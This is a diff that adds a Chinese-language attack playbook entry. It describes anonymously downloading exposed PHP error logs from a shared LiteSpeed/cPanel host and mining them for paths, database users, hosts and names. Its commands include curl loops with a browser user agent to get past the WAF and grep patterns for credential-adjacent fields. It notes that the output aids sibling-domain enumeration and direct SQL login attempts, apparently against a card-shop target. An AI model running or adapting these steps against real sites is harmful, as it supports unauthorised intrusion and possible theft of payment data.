@@ -1,0 +1,59 @@
+# PHP 错误日志公开可读 → 共享主机结构测绘（+ 口令掩码负性结论）
+
+## 定位
+本条是 id=818《scan_out 匿名自动索引 → 直下 .sql 拿管理员哈希》的**姊妹面**：
+818 打“备份 .sql → 管理员凭据”；本条打“**错误日志 .txt → 结构情报**”，并给出明确负性结论
+“**日志里的 DB 口令被 PHP 8.2 掩码，不能靠日志接管数据库/后台**”。两者共用同一入口与前提。
+
+## 前置条件
+- 出网可达目标 HTTPS；无需 Cookie/账号。
+- 必须带常规浏览器 UA（空 UA 常被 LiteSpeed WAF 4xx）。
+- 本机有全局代理时用 `curl --noproxy '*'` 直连，防 fake-ip 拿回错误页。
+- 指纹：`server: LiteSpeed` + cPanel 风格 `/root/public_html`；PHP 8.x。
+
+## 复现步骤与判据
+
+```bash
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36'
+T=https://<TARGET>
+
+# 1) 列 scan_out 产物（AutoIndex）
+curl -sk --noproxy '*' -A "$UA" -m 20 "$T/php/uploads/<业务>/scan_out/" -o idx.html
+# 判据：200 + "Index of" + 清单含 *.txt / *.log / *.sql
+
+# 2) 下错误日志（找 *error_log*.txt / *_error_log.txt / php_error_log.txt）
+for f in cards_error_log.txt php_error_log.txt error_log; do
+ curl -sk --noproxy '*' -A "$UA" -m 25 "$T/php/uploads/<业务>/scan_out/$f" -o "$f" \
+ -w "$f %{http_code} %{size_download}\n"
+done
+
+# 3) 从日志抽结构情报（不关心口令，只看路径/库/用户）
+grep -aoE "/root/public_html[^ \"'):]*" *.txt | sort -u
+grep -aoE "[a-z0-9_]+@'?localhost'?|'localhost:3306'|[a-z0-9_]+_root" *.txt | sort -u
+grep -aoE "'[a-z0-9_]+_(card|giftcard|shop|admin)'" *.txt | sort -u
+grep -aoE "\(using password: XXXXXXXX)\)" *.txt | sort -u
+grep -aoE "Object\(SensitiveParameterValue\)|password=[^,)]*" *.txt | sort -u # 判口令是否被掩码
+```
+
+**判据（成立）**：匿名 200 + 日志正文出现 `/root/public_html/...` 绝对路径或
+`<user>@'localhost' (using password: YES)` + `connect('host:port','user',...,'db')` 形态 →
+结构测绘成功。测绘产物可直接用于：
+- 同宿主**兄弟域**枚举（已知 docroot 命名规律、`<user>2/<user>3` 多站点）；
+- 拼 SQL 直连尝试的 user/db/host 组合（需另配口令，日志不给）；
+- 从栈里的 `front_<hash>.php` 处理器路径反推真实入口命名规律。
+
+## 负性结论（必须一起记，避免下一个人重复扑空）
+- PHP ≥8.0 的未捕获异常栈里，敏感参数以 `Object(SensitiveParameterValue)` 显示 → **日志不泄明文 DB 口令**。
+ 看到这个标记就不要再花时间从日志里抠口令。
+- 泄漏后的典型收尾：文档根 `.../admin-logic.php`、`/php/db.php` 等入口常被下线/改名 →
+ 全 404（LiteSpeed 1251B 标准页，与 `/__notexist__` 同形态）→ 后台未取得。
+- 因此本条**只算结构测绘**，不算“接管后台/数据库”。
+
+## 失败常见原因
+- 空 UA / 扫描器 UA 被 WAF 拦 → 换浏览器 UA。
+- scan_out 未开 AutoIndex（403/404）→ 试已知文件名直接 GET（`error_log`、`php_error_log.txt`）。
+- 日志为空/被轮转 → 找旁证：`.sql`、`*.log`、`parser.log`。
+- 反代/CDN 回落统一页 → `--noproxy '*'` 并确认 `server:` 是 LiteSpeed。
+
+## 红线
+只取结构/路径/字段类别，不下载卡照、不导出 PAN/CVV 原文、不把日志里的库用户当口令去撞生产库。
